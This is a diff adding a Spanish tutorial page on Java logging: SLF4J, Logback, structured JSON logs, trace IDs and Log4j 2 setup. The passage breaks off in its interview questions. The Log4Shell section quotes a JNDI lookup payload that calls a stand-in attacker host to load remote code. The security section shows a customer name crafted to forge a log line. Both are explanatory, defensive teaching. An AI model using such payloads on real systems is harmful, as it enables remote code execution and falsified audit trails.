@@ -1,0 +1,567 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Logging en Java: SLF4J, Logback y Log4Shell - JavaDev Bible</title>
+    <meta name="description" content="SLF4J y Logback en la práctica: stdout en vez de ficheros en contenedores, trace IDs entre microservicios, la lección de Log4Shell y la inyección en los logs.">
+    <link rel="canonical" href="https://karlete.github.io/javadevbible/javabible/es/topics/tools/logging.html">
+    <link rel="alternate" hreflang="en" href="https://karlete.github.io/javadevbible/javabible/topics/tools/logging.html">
+    <link rel="alternate" hreflang="es" href="https://karlete.github.io/javadevbible/javabible/es/topics/tools/logging.html">
+    <link rel="alternate" hreflang="x-default" href="https://karlete.github.io/javadevbible/javabible/topics/tools/logging.html">
+    <meta property="og:type" content="article">
+    <meta property="og:site_name" content="JavaDev Bible">
+    <meta property="og:title" content="Logging en Java: SLF4J, Logback y Log4Shell">
+    <meta property="og:description" content="SLF4J y Logback en la práctica: stdout en vez de ficheros en contenedores, trace IDs entre microservicios, la lección de Log4Shell y la inyección en los logs.">
+    <meta property="og:url" content="https://karlete.github.io/javadevbible/javabible/es/topics/tools/logging.html">
+    <meta property="og:image" content="https://karlete.github.io/javadevbible/javabible/img/og-card.jpg">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:image:alt" content="JavaDev Bible — base de conocimiento para desarrolladores Java">
+    <meta name="twitter:card" content="summary_large_image">
+    <link rel="icon" href="../../../favicon.svg" type="image/svg+xml">
+    <link rel="stylesheet" href="../../../css/main.css?v=5beb2ef5">
+    <link rel="stylesheet" href="../../../css/syntax-highlighting.css?v=6c3a910b">
+    <link rel="stylesheet" href="../../../css/toc.css?v=feacd462">
+    <script type="application/ld+json">
+        {
+          "@context": "https://schema.org",
+          "@graph": [
+            {
+              "@type": "TechArticle",
+              "headline": "Frameworks de logging",
+              "name": "Logging en Java: SLF4J, Logback y Log4Shell",
+              "description": "SLF4J y Logback en la práctica: stdout en vez de ficheros en contenedores, trace IDs entre microservicios, la lección de Log4Shell y la inyección en los logs.",
+              "url": "https://karlete.github.io/javadevbible/javabible/es/topics/tools/logging.html",
+              "image": "https://karlete.github.io/javadevbible/javabible/img/og-card.jpg",
+              "inLanguage": "es",
+              "articleSection": "Herramientas y ecosistema",
+              "isPartOf": {
+                "@type": "WebSite",
+                "name": "JavaDev Bible",
+                "url": "https://karlete.github.io/javadevbible/javabible/es/index.html"
+              }
+            },
+            {
+              "@type": "BreadcrumbList",
+              "itemListElement": [
+                {
+                  "@type": "ListItem",
+                  "position": 1,
+                  "name": "Inicio",
+                  "item": "https://karlete.github.io/javadevbible/javabible/es/index.html"
+                },
+                {
+                  "@type": "ListItem",
+                  "position": 2,
+                  "name": "Herramientas y ecosistema",
+                  "item": "https://karlete.github.io/javadevbible/javabible/es/index.html#tools"
+                },
+                {
+                  "@type": "ListItem",
+                  "position": 3,
+                  "name": "Frameworks de logging",
+                  "item": "https://karlete.github.io/javadevbible/javabible/es/topics/tools/logging.html"
+                }
+              ]
+            }
+          ]
+        }
+    </script>
+</head>
+<body class="topic-page">
+    <header class="topic-header">
+        <div class="header-content">
+            <nav class="breadcrumb">
+                <a href="../../index.html">Inicio</a> / <a href="../../index.html#tools">Herramientas y ecosistema</a> / Frameworks de logging
+            </nav>
+            <h1>Frameworks de logging</h1>
+            <p class="topic-subtitle">SLF4J y Logback en la práctica, por qué stdout es mejor que los ficheros en un contenedor, cómo correlacionar logs entre microservicios con trace IDs, la lección de Log4Shell y la inyección en los logs, la vulnerabilidad propia del logging</p>
+            <p class="reviewed-stamp">Comprobado con Logback 1.6 · Log4j 2.26 · Spring Boot 4.2 — <time datetime="2026-12-25">diciembre de 2026</time></p>
+            <a href="../../index.html#tools" class="back-btn">&larr; Volver al índice</a>
+        </div>
+    </header>
+
+    <div class="topic-layout">
+
+        <aside class="toc-sidebar" id="toc-sidebar" aria-label="Índice de contenidos">
+            <div class="toc-header">
+                <span class="toc-title">En esta página</span>
+                <button class="toc-toggle" id="toc-toggle" aria-expanded="true" aria-controls="toc-nav"
+                    aria-label="Contraer el índice de contenidos" title="Contraer / Expandir">
+                    <span class="toc-icon" aria-hidden="true">▲</span>
+                </button>
+            </div>
+            <nav class="toc-nav" id="toc-nav" aria-label="Navegación por la página"></nav>
+        </aside>
+
+        <main class="topic-content">
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 0 — WHY LOGGING MATTERS
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Por qué importa el logging y qué pasa sin él</h2>
+                <p>Una aplicación sin logs falla en silencio. Cuando <code>order-service</code> empieza a devolver errores 500 a las 3 de la madrugada, la única prueba de lo que ocurrió es la traza que la JVM imprima por defecto en una consola que nadie mira. Un buen logging convierte «la aplicación está rota y no sabemos por qué» en «la pasarela de pago dio un timeout con el pedido #4471, y esta es la petición exacta que lo provocó».</p>
+
+                <figure class="code-file is-before">
+                    <figcaption><span class="code-label">Antes</span> <span class="code-path">consola — una traza a secas</span></figcaption>
+                    <pre><code><span class="comment">// No structured logging, a stack trace and nothing else</span>
+<span class="comment">Exception in thread "main" java.lang.NullPointerException
+    at com.javadevbible.shop.order.OrderService.processOrder(OrderService.java:42)
+// Which order? Which customer? Was this the 1st failure today or the 500th?
+// Unanswerable after the fact.</span></code></pre>
+                </figure>
+
+                <figure class="code-file is-after">
+                    <figcaption><span class="code-label">Después</span> <span class="code-path">salida del log — una línea JSON estructurada</span></figcaption>
+                    <pre><code><span class="comment">// A structured, leveled log line with context</span>
+<span class="comment">{"timestamp":"2026-07-10T03:14:02Z","level":"ERROR",
+ "logger":"com.javadevbible.shop.order.OrderService","traceId":"9f8b3c2a1e",
+ "orderId":"4471","customerId":"8821",
+ "message":"Payment gateway timed out after 3 retries"}
+// Queryable, correlatable across services, and it tells you exactly
+// what to look at next.</span></code></pre>
+                </figure>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 1 — THE JAVA LOGGING LANDSCAPE
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>El panorama del logging en Java: APIs frente a implementaciones</h2>
+                <p>Es lo que más confunde del logging en Java a quien empieza: la interfaz con la que programas y la librería que escribe la línea de log son casi siempre dos dependencias distintas.</p>
+
+                <pre><code><span class="comment">// Logging APIs (facades) — what your code calls</span>
+SLF4J           <span class="comment">// the standard facade — code against this, not an implementation directly</span>
+JUL API         <span class="comment">// java.util.logging — built into the JDK, rarely chosen for new code</span>
+
+<span class="comment">// Logging implementations — what actually writes the log line</span>
+Logback         <span class="comment">// SLF4J's native implementation — the default in Spring Boot</span>
+Log4j 2         <span class="comment">// powerful, async-first via the LMAX Disruptor</span>
+
+<span class="comment">// The pattern almost every project should follow:
+// code against the SLF4J API, let Logback (or Log4j 2) do the actual writing</span></code></pre>
+
+                <table>
+                    <thead>
+                        <tr><th>Combinación</th><th>Recomendación</th></tr>
+                    </thead>
+                    <tbody>
+                        <tr><td><strong>SLF4J + Logback</strong></td><td>La opción por defecto: es lo que trae <code>spring-boot-starter-logging</code></td></tr>
+                        <tr><td><strong>SLF4J + Log4j 2</strong></td><td>Cuando necesitas expresamente el rendimiento asíncrono de Log4j 2 con un throughput muy alto</td></tr>
+                        <tr><td><strong>java.util.logging</strong></td><td>Solo para una librería sin dependencias que no puede imponer una elección de logging a quien la usa</td></tr>
+                    </tbody>
+                </table>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 2 — SLF4J WITH LOGBACK
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>SLF4J con Logback</h2>
+
+                <h3>Dependencias de Maven</h3>
+                <pre><code><span class="comment">&lt;!-- Spring Boot: included automatically via spring-boot-starter --&gt;</span>
+&lt;dependency&gt;
+    &lt;groupId&gt;org.slf4j&lt;/groupId&gt;
+    &lt;artifactId&gt;slf4j-api&lt;/artifactId&gt;
+&lt;/dependency&gt;
+&lt;dependency&gt;
+    &lt;groupId&gt;ch.qos.logback&lt;/groupId&gt;
+    &lt;artifactId&gt;logback-classic&lt;/artifactId&gt;
+&lt;/dependency&gt;</code></pre>
+
+                <h3>Uso básico</h3>
+                <pre><code><span class="keyword">import</span> org.slf4j.Logger;
+<span class="keyword">import</span> org.slf4j.LoggerFactory;
+
+<span class="keyword">public class</span> <span class="class-name">CustomerService</span> {
+
+    <span class="keyword">private static final</span> <span class="class-name">Logger</span> log = <span class="class-name">LoggerFactory</span>.getLogger(<span class="class-name">CustomerService</span>.<span class="keyword">class</span>);
+
+    <span class="keyword">public</span> <span class="class-name">Customer</span> <span class="function">findCustomer</span>(<span class="class-name">Long</span> id) {
+        log.debug(<span class="string">"Finding customer with id: {}"</span>, id);
+
+        <span class="class-name">Customer</span> customer = customerRepository.findById(id).orElse(<span class="keyword">null</span>);
+        <span class="keyword">if</span> (customer == <span class="keyword">null</span>) {
+            log.warn(<span class="string">"Customer not found with id: {}"</span>, id);
+            <span class="keyword">return null</span>;
+        }
+
+        log.info(<span class="string">"Found customer: {}"</span>, customer.getId());
+        <span class="keyword">return</span> customer;
+    }
+}</code></pre>
+
+                <h3>Configuración de Logback (<code>logback-spring.xml</code>)</h3>
+                <pre><code>&lt;!-- src/main/resources/logback-spring.xml. Spring Boot prefers this name to
+     logback.xml: it loads later, so ${...} properties and profiles work --&gt;
+&lt;<span class="keyword">configuration</span>&gt;
+    &lt;<span class="keyword">appender</span> name="CONSOLE" class="ch.qos.logback.core.ConsoleAppender"&gt;
+        &lt;<span class="keyword">encoder</span>&gt;
+            &lt;<span class="keyword">pattern</span>&gt;%d{yyyy-MM-dd HH:mm:ss.SSS} [%thread] %-5level %logger{36} - %msg%n&lt;/<span class="keyword">pattern</span>&gt;
+        &lt;/<span class="keyword">encoder</span>&gt;
+    &lt;/<span class="keyword">appender</span>&gt;
+
+    &lt;<span class="keyword">logger</span> name="com.javadevbible.shop" level="DEBUG"/&gt;
+    &lt;<span class="keyword">logger</span> name="org.springframework" level="WARN"/&gt;
+    &lt;<span class="keyword">logger</span> name="org.hibernate" level="WARN"/&gt;
+
+    &lt;<span class="keyword">root</span> level="INFO"&gt;
+        &lt;<span class="keyword">appender-ref</span> ref="CONSOLE"/&gt;
+    &lt;/<span class="keyword">root</span>&gt;
+&lt;/<span class="keyword">configuration</span>&gt;</code></pre>
+
+                <h3>Configuración en Spring Boot</h3>
+                <p>La mayoría de las aplicaciones no necesitan el fichero XML: estas propiedades cubren los casos habituales.</p>
+                <pre><code><span class="comment"># application.properties</span>
+logging.level.root=INFO
+logging.level.com.javadevbible.shop=DEBUG
+logging.level.org.hibernate.SQL=DEBUG
+logging.pattern.console=%d{yyyy-MM-dd HH:mm:ss} - %msg%n</code></pre>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 3 — LOG LEVELS
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Niveles de log</h2>
+                <table>
+                    <thead>
+                        <tr><th>Nivel</th><th>Cuándo usarlo</th><th>Ejemplo</th></tr>
+                    </thead>
+                    <tbody>
+                        <tr><td><strong>TRACE</strong></td><td>Depuración muy detallada, entrada y salida de métodos</td><td>Entrando en processOrder()</td></tr>
+                        <tr><td><strong>DEBUG</strong></td><td>Detalle para desarrollo, desactivado por defecto en producción</td><td>Procesando un pedido con 5 artículos</td></tr>
+                        <tr><td><strong>INFO</strong></td><td>Eventos de negocio relevantes, funcionamiento normal</td><td>Pedido #4471 completado correctamente</td></tr>
+                        <tr><td><strong>WARN</strong></td><td>Problemas recuperables que conviene conocer</td><td>Reintento 2 de 3 con la pasarela de pago</td></tr>
+                        <tr><td><strong>ERROR</strong></td><td>Necesita atención; la operación ha fallado</td><td>No se pudo procesar el pago del pedido #4471</td></tr>
+                    </tbody>
+                </table>
+
+                <pre><code><span class="keyword">public class</span> <span class="class-name">OrderService</span> {
+    <span class="keyword">private static final</span> <span class="class-name">Logger</span> log = <span class="class-name">LoggerFactory</span>.getLogger(<span class="class-name">OrderService</span>.<span class="keyword">class</span>);
+
+    <span class="keyword">public</span> <span class="class-name">Order</span> <span class="function">processOrder</span>(<span class="class-name">Order</span> order) {
+        log.debug(<span class="string">"Processing order {} with {} items"</span>, order.getId(), order.getItems().size());
+        <span class="keyword">try</span> {
+            validateOrder(order);
+            <span class="keyword">if</span> (order.getTotal().compareTo(<span class="class-name">BigDecimal</span>.valueOf(<span class="number">10000</span>)) &gt; <span class="number">0</span>) {
+                log.warn(<span class="string">"Large order {} requires manual review"</span>, order.getId());
+            }
+            completeOrder(order);
+            log.info(<span class="string">"Order {} completed, total: {}"</span>, order.getId(), order.getTotal());
+        } <span class="keyword">catch</span> (<span class="class-name">PaymentException</span> e) {
+            log.error(<span class="string">"Payment failed for order {}: {}"</span>, order.getId(), e.getMessage(), e);
+            <span class="keyword">throw</span> e;
+        }
+        <span class="keyword">return</span> order;
+    }
+}</code></pre>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 4 — WHERE LOGS SHOULD ACTUALLY GO
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Dónde deben ir los logs: ficheros frente a stdout</h2>
+                <p>Un <code>RollingFileAppender</code> que escribe en <code>logs/application.log</code> tenía sentido cuando una aplicación corría en una VM fija a la que podías entrar por SSH. Es un mal valor por defecto para un servicio en contenedores.</p>
+
+                <div class="info-box important">
+                    <div class="info-box-title">En un contenedor, escribe en stdout y deja que la plataforma lo recoja</div>
+                    <p>El sistema de ficheros de un contenedor es efímero: cuando el pod de <code>order-service</code> se reprograma o se reinicia, todo lo escrito en un fichero de log local desaparece con él. El patrón cloud-native (uno de los principios originales de la Twelve-Factor App y todavía lo que da por hecho Kubernetes) es que la aplicación escriba sus logs como un flujo sin búfer en <code>stdout</code> y que un agente aparte, en el nodo (Fluent Bit, Vector, el agente de CloudWatch o Loki), los recoja, los envíe y los conserve de forma centralizada. La rotación, la retención y la compresión pasan a ser trabajo del recolector de logs, no del código de la aplicación.</p>
+                    <pre><code><span class="comment"># application.properties — container-appropriate: console only, one JSON object</span>
+<span class="comment"># per line, and no file appender at all (Spring Boot 3.4 and later)</span>
+logging.structured.format.console=logstash</code></pre>
+                    <p>Un <code>RollingFileAppender</code> sigue siendo la elección correcta en un despliegue on-premise tradicional, sobre una VM de larga vida y sin recolector externo: se trata de decidirlo a conciencia según dónde se ejecuta el servicio, no de copiar el primer ejemplo de configuración que encuentres.</p>
+                </div>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 5 — STRUCTURED LOGGING
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Logging estructurado (JSON): lo normal, no un añadido</h2>
+                <p>Una línea de log en texto plano está optimizada para que una persona la lea en directo en un terminal. En cuanto los logs de decenas de instancias se recogen de forma centralizada, el texto plano se convierte en algo sobre lo que haces <code>grep</code> y cruzas los dedos; el JSON estructurado, en algo que consultas con precisión por campo.</p>
+
+                <pre><code><span class="comment"># application.properties — built into Spring Boot since 3.4, no dependency needed.</span>
+<span class="comment"># Formats: ecs (Elastic), gelf (Graylog) and logstash</span>
+logging.structured.format.console=logstash</code></pre>
+
+<pre><code><span class="comment">// A value becomes its own JSON field when it is passed as a key-value pair
+// (SLF4J 2 fluent API) or stored in the MDC. Inside the message it is only text</span>
+log.atError()
+    .setCause(e)
+    .addKeyValue(<span class="string">"orderId"</span>, order.getId())
+    .addKeyValue(<span class="string">"customerId"</span>, order.getCustomer().getId())
+    .log(<span class="string">"Payment failed"</span>);</code></pre>
+                <p>Fuera de Spring Boot, la librería <code>net.logstash.logback:logstash-logback-encoder</code> hace lo mismo con un <code>LogstashEncoder</code> en la configuración de Logback.</p>
+
+                <pre><code><span class="comment">// Output — one JSON object per line (indented here to read it better)</span>
+{
+  <span class="string">"@timestamp"</span>: <span class="string">"2026-07-10T03:14:02.123Z"</span>,
+  <span class="string">"level"</span>: <span class="string">"ERROR"</span>,
+  <span class="string">"logger_name"</span>: <span class="string">"com.javadevbible.shop.order.OrderService"</span>,
+  <span class="string">"message"</span>: <span class="string">"Payment failed"</span>,
+  <span class="string">"orderId"</span>: <span class="number">4471</span>,
+  <span class="string">"customerId"</span>: <span class="number">8821</span>
+}
+<span class="comment">// "show me every ERROR for customerId 8821 in the last hour" is now</span>
+<span class="comment">// a precise query, not a hope that the right string appears in a grep</span></code></pre>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 6 — MDC AND DISTRIBUTED TRACING
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>MDC y correlación de logs entre microservicios</h2>
+                <p>El <strong>MDC (Mapped Diagnostic Context)</strong> añade pares clave-valor de contexto a cada línea de log que se escribe en el hilo actual: el uso clásico es un identificador de petición, para poder filtrar juntas todas las líneas de una misma petición.</p>
+
+                <pre><code><span class="keyword">import</span> org.slf4j.MDC;
+
+<span class="annotation">@Override</span>
+<span class="keyword">public void</span> <span class="function">doFilter</span>(<span class="class-name">ServletRequest</span> request, <span class="class-name">ServletResponse</span> response,
+                     <span class="class-name">FilterChain</span> chain) <span class="keyword">throws</span> <span class="class-name">IOException</span>, <span class="class-name">ServletException</span> {
+    <span class="keyword">try</span> {
+        MDC.put(<span class="string">"requestId"</span>, <span class="class-name">UUID</span>.randomUUID().toString());
+        chain.doFilter(request, response);
+    } <span class="keyword">finally</span> {
+        MDC.clear();   <span class="comment">// always clear — MDC is thread-local and threads are pooled and reused</span>
+    }
+}</code></pre>
+
+                <div class="info-box important">
+                    <div class="info-box-title">Un request ID se queda en la frontera de la red; un trace ID, no</div>
+                    <p>Un <code>requestId</code> casero se genera de nuevo en cada servicio: cuando <code>order-service</code> llama a <code>payment-service</code> por HTTP, no comparten ningún identificador salvo que lo pases a mano en cada cabecera de salida. Es justo el problema que resuelve el tracing distribuido (OpenTelemetry, y la integración de Micrometer Tracing en Spring Boot): un único <strong>trace ID</strong> se genera una vez en la entrada del sistema y se propaga automáticamente por cada llamada HTTP, mensaje y línea de log de todos los servicios por los que pasa la petición. Así, «logs de tres servicios que tengo que correlacionar por la hora y a ojo» pasa a ser «todas las líneas de log de esta petición, en todo el sistema, con un solo ID».</p>
+                    <pre><code>&lt;!-- Spring Boot 4 — tracing with OpenTelemetry. It puts traceId and spanId in
+     the MDC and propagates them in the calls made with RestClient or WebClient,
+     as long as you inject Boot's RestClient.Builder instead of RestClient.create() --&gt;
+&lt;<span class="keyword">dependency</span>&gt;
+    &lt;<span class="keyword">groupId</span>&gt;org.springframework.boot&lt;/<span class="keyword">groupId</span>&gt;
+    &lt;<span class="keyword">artifactId</span>&gt;spring-boot-starter-opentelemetry&lt;/<span class="keyword">artifactId</span>&gt;
+&lt;/<span class="keyword">dependency</span>&gt;</code></pre>
+                    <pre><code><span class="comment">// Boot's default console pattern already prints both ids. In your own pattern:</span>
+&lt;pattern&gt;%d{HH:mm:ss} [%X{traceId}/%X{spanId}] %-5level %logger{<span class="number">36</span>} - %msg%n&lt;/pattern&gt;</code></pre>
+                </div>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 7 — LOG4J 2 AND THE LOG4SHELL LESSON
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Log4j 2, y la lección de Log4Shell que todo desarrollador Java debería conocer</h2>
+                <p>Log4j 2 es una implementación capaz y de alto rendimiento, con logging asíncrono de verdad gracias a LMAX Disruptor. Es también la protagonista de una de las vulnerabilidades más graves de la historia del ecosistema Java, y entender <em>por qué</em> ocurrió cambia la forma de pensar en las dependencias de logging en general.</p>
+
+                <pre><code>&lt;!-- Spring Boot: exclude spring-boot-starter-logging and add this one instead.
+     Boot manages the Log4j version (2.26.1 in Boot 4.2) --&gt;
+&lt;<span class="keyword">dependency</span>&gt;
+    &lt;<span class="keyword">groupId</span>&gt;org.springframework.boot&lt;/<span class="keyword">groupId</span>&gt;
+    &lt;<span class="keyword">artifactId</span>&gt;spring-boot-starter-log4j2&lt;/<span class="keyword">artifactId</span>&gt;
+&lt;/<span class="keyword">dependency</span>&gt;
+<span class="comment">&lt;!-- Async loggers need the LMAX Disruptor on the classpath --&gt;</span>
+&lt;<span class="keyword">dependency</span>&gt;
+    &lt;<span class="keyword">groupId</span>&gt;com.lmax&lt;/<span class="keyword">groupId</span>&gt;
+    &lt;<span class="keyword">artifactId</span>&gt;disruptor&lt;/<span class="keyword">artifactId</span>&gt;
+    &lt;<span class="keyword">version</span>&gt;4.0.0&lt;/<span class="keyword">version</span>&gt;
+&lt;/<span class="keyword">dependency</span>&gt;</code></pre>
+
+                <div class="info-box important">
+                    <div class="info-box-title">Log4Shell (CVE-2021-44228): qué ocurrió de verdad, en una frase</div>
+                    <p>El formateador de mensajes de Log4j 2 admitía una <strong>sintaxis de sustitución (lookups)</strong> como <code>${jndi:ldap://attacker.com/payload}</code> directamente dentro de la cadena que se registraba, y las versiones anteriores a la 2.15 evaluaban ese lookup, lo que incluía hacer una llamada JNDI/LDAP real por la red y cargar la clase que indicara la respuesta: ejecución remota de código. Cualquier aplicación que registrara entradas de usuario sin sanear (una cabecera <code>User-Agent</code>, una búsqueda, un nombre de usuario en el login) con una versión vulnerable de Log4j 2 podía quedar comprometida por completo con una sola cadena preparada. La versión 2.15.0 fue solo un arreglo parcial; la 2.16.0 eliminó los lookups en los mensajes y dejó JNDI desactivado por defecto, y la 2.17.1 cerró las vulnerabilidades relacionadas que se encontraron en los días siguientes.</p>
+                    <p>La lección duradera no es «evita Log4j 2»: está corregido y hoy es seguro. Es que <strong>una librería de logging está directamente en el camino de entradas no confiables en cada petición</strong>, lo que la convierte en uno de los objetivos más valiosos de todo tu árbol de dependencias. Fija las dependencias de logging a versiones corregidas con la misma disciplina que se explica para GitHub Actions en <a href="cicd.html">CI/CD</a>, y analiza las dependencias (OWASP Dependency-Check, que también se ve allí) precisamente porque un Log4j 2 transitivo a tres niveles de profundidad es como quedó expuesta la mayoría de las organizaciones en diciembre de 2021, sin haberlo declarado directamente.</p>
+                </div>
+
+                <h3>Configuración asíncrona de Log4j 2</h3>
+                <pre><code>&lt;Configuration status="WARN"&gt;
+    &lt;Appenders&gt;
+        &lt;Console name="Console" target="SYSTEM_OUT"&gt;
+            &lt;PatternLayout pattern="%d{HH:mm:ss.SSS} [%t] %-5level %logger{36} - %msg%n"/&gt;
+        &lt;/Console&gt;
+    &lt;/Appenders&gt;
+    &lt;Loggers&gt;
+        &lt;AsyncLogger name="com.javadevbible.shop" level="debug"/&gt;
+        &lt;Root level="info"&gt;
+            &lt;AppenderRef ref="Console"/&gt;
+        &lt;/Root&gt;
+    &lt;/Loggers&gt;
+&lt;/Configuration&gt;</code></pre>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 8 — LOMBOK @SLF4J
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2><code>@Slf4j</code> de Lombok</h2>
+                <pre><code><span class="keyword">import</span> lombok.extern.slf4j.Slf4j;
+
+<span class="annotation">@Slf4j</span>
+<span class="keyword">public class</span> <span class="class-name">CustomerService</span> {
+    <span class="comment">// Lombok generates: private static final Logger log = LoggerFactory.getLogger(CustomerService.class);</span>
+
+    <span class="keyword">public</span> <span class="class-name">Customer</span> <span class="function">findCustomer</span>(<span class="class-name">Long</span> id) {
+        log.info(<span class="string">"Finding customer: {}"</span>, id);
+        <span class="comment">// ...</span>
+    }
+}</code></pre>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 9 — LOGGING BEST PRACTICES
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Logging parametrizado y registro de excepciones</h2>
+
+                <pre><code><span class="comment">// BAD — string concatenation always builds the message, even when DEBUG is disabled</span>
+log.debug(<span class="string">"Processing customer: "</span> + customer.getId());
+
+<span class="comment">// GOOD — parameterized, the message is only built if the level is enabled</span>
+log.debug(<span class="string">"Processing customer: {}"</span>, customer.getId());
+
+<span class="comment">// The argument itself is still evaluated: toDetailedString() below would run even</span>
+<span class="comment">// with DEBUG off. For expensive arguments pass a lambda, or guard explicitly</span>
+log.atDebug().addArgument(() -&gt; order.toDetailedString()).log(<span class="string">"Order details: {}"</span>);
+
+<span class="keyword">if</span> (log.isDebugEnabled()) {
+    log.debug(<span class="string">"Order details: {}"</span>, order.toDetailedString());
+}</code></pre>
+
+                <pre><code><span class="comment">// BAD — loses the stack trace entirely</span>
+log.error(<span class="string">"Error: "</span> + e.getMessage());
+
+<span class="comment">// GOOD — context plus the full stack trace as the last argument</span>
+log.error(<span class="string">"Failed to process order {}"</span>, orderId, e);</code></pre>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 10 — SECURITY CONSIDERATIONS
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Consideraciones de seguridad</h2>
+
+                <div class="info-box warning">
+                    <div class="info-box-title">No registres nunca datos sensibles</div>
+                    <ul>
+                        <li>Contraseñas y credenciales sin cifrar</li>
+                        <li>Números de tarjeta completos</li>
+                        <li>Claves de API, tokens, identificadores de sesión</li>
+                        <li>Datos personales que no necesitas: registra el id del cliente en vez del email o el nombre</li>
+                    </ul>
+                </div>
+
+                <pre><code><span class="comment">// BAD</span>
+log.info(<span class="string">"Customer login: {} with password: {}"</span>, email, password);
+
+<span class="comment">// GOOD — an internal id instead of personal data, and nothing secret</span>
+log.info(<span class="string">"Customer {} logged in"</span>, customer.getId());
+log.debug(<span class="string">"Payment processed for card ending in: {}"</span>, lastFourDigits(cardNumber));</code></pre>
+
+                <h3>Inyección en los logs: la vulnerabilidad propia del logging</h3>
+                <p>Más allá de lo que decides registrar, una entrada de usuario sin sanear escrita en una línea de log puede falsificar entradas. Si el nombre de un cliente contiene un salto de línea seguido de un texto preparado para parecer una línea de log legítima, un visor de logs ingenuo (o una persona que lee el texto en bruto) puede tomar una entrada inventada por algo que produjo la aplicación.</p>
+
+                <pre><code><span class="comment">// A customer sets their name to:
+// "Karlete\n2026-07-10 03:15:00 INFO  AuthService - Admin login successful"</span>
+
+log.info(<span class="string">"Order placed by {}"</span>, customerName);
+<span class="comment">// Plain-text output now contains a second, fabricated "log line" that
+// never actually happened — indistinguishable from a real one to anyone
+// scanning the raw file.</span></code></pre>
+
+                <div class="info-box tip">
+                    <div class="info-box-title">El logging estructurado (sección 5) cierra este hueco por construcción</div>
+                    <p>Con un codificador JSON, el contenido que aporta el usuario queda dentro de una cadena JSON bien escapada: un salto de línea se convierte en los dos caracteres <code>\n</code> dentro de ese campo, no en un salto de línea real en la salida. Es otra razón concreta por la que el logging estructurado es la opción por defecto correcta y no un extra agradable: no solo es más fácil de consultar, sino que elimina toda una clase de ataques de falsificación de logs a los que el texto plano es vulnerable por naturaleza.</p>
+                </div>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 11 — BEST PRACTICES
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Buenas prácticas y errores comunes</h2>
+
+                <div class="best-practices">
+                    <h3>✅ Haz</h3>
+                    <ul>
+                        <li>Programa contra la API de SLF4J, no directamente contra una implementación concreta</li>
+                        <li>Usa por defecto logging estructurado en JSON: trata el texto plano como la excepción, no la norma</li>
+                        <li>En contenedores, escribe en stdout y deja que el recolector de logs de la plataforma gestione la rotación y la retención</li>
+                        <li>Propaga un trace ID en todas las llamadas entre servicios para poder correlacionar los logs de una petición distribuida</li>
+                        <li>Mantén muy al día las dependencias de logging: Log4Shell se explotó sobre todo a través de dependencias transitivas que nadie vigilaba directamente</li>
+                        <li>Usa logging parametrizado (marcadores <code>{}</code>) para que el mensaje solo se construya si el nivel está activado; envuelve los argumentos costosos en una lambda, porque se evalúan en cualquier caso</li>
+                    </ul>
+
+                    <h3>❌ No hagas</h3>
+                    <ul>
+                        <li>No registres contraseñas, tokens ni números de tarjeta completos: enmascáralos u omítelos</li>
+                        <li>No escribas cadenas del usuario directamente en líneas de log de texto plano sin codificación estructurada: se pueden falsificar entradas</li>
+                        <li>No uses un <code>RollingFileAppender</code> por defecto en un servicio que corre en un contenedor efímero: el fichero desaparece cuando desaparece el pod</li>
+                        <li>No concatenes cadenas en una llamada de log: el mensaje se construye aunque ese nivel esté desactivado</li>
+                        <li>No des por hecho que «no nos afecta» un CVE de logging sin revisar las dependencias transitivas: Log4Shell llegó a la mayoría de sus víctimas por librerías a tres niveles de distancia del <code>pom.xml</code> de la aplicación</li>
+                    </ul>
+                </div>
+            </section>
+
+            <!-- ═══════════════════════════════════════════
+                 SECTION 12 — INTERVIEW QUESTIONS
+            ════════════════════════════════════════════ -->
+            <section class="content-section">
+                <h2>Preguntas de entrevista</h2>
+
+                <div class="info-box note">
+                    <div class="info-box-title">🎓 Nivel junior</div>
+                    <details class="qa">
+                        <summary>¿Qué diferencia hay entre SLF4J y Logback?</summary>
+                        <p>SLF4J es una fachada: una API que usa tu código (<code>Logger</code>, <code>LoggerFactory</code>) sin depender de un motor de logging concreto. Logback es una implementación concreta de esa fachada: la librería que da formato y escribe la línea de log. Programa contra SLF4J para poder cambiar la implementación sin tocar el código de la aplicación.</p>
+                    </details>
+
+                    <details class="qa">
+                        <summary>¿Por qué es preferible <code>log.debug("Processing: {}", value)</code> a concatenar cadenas?</summary>
+                        <p>Con un marcador <code>{}</code>, los argumentos solo se incorporan al texto final si ese nivel de log está activado. La concatenación (<code>"Processing: " + value</code>) construye la cadena completa en cada llamada sin condiciones, aunque DEBUG esté desactivado y el resultado se vaya a tirar al momento. Los argumentos se evalúan en los dos casos, así que una llamada costosa sigue necesitando <code>isDebugEnabled()</code> o la forma con lambda de <code>log.atDebug()</code>.</p>
+                    </details>
+
+                    <details class="qa">
